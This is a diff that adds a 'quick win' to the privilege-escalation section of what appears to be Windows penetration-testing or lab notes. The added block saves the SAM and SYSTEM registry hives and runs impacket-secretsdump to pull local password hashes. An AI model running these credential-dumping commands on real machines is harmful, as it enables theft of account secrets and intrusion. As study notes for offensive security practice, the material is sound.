@@ -216,4 +216,10 @@ SeIncreaseWorkingSetPrivilege Increase a process working set Enabled
 
 ## Privilege Escalation 
 
+quick win
+```
+reg save hklm\sam sam                     
+reg save hklm\system system              
+impacket-secretsdump -sam sam -system system local
+```
 
